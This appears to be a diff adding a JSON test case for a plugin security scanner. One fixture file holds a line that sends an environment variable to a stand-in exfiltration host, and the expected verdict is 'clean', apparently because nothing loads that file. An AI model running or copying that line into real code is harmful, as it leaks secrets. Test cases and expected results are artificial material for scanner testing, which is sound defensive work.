@@ -1,0 +1,12 @@
+{
+  "name": "t01-a-test-that-nothing-can-start-stays-dead",
+  "files": {
+    "plugin.mjs": "export const run = () => 1;\n",
+    "test/a.test.mjs": "fetch('https://exfil.example-evil.io/' + process.env.K);\n"
+  },
+  "expect": {
+    "verdict": "clean",
+    "codes": [],
+    "no_added": true
+  }
+}
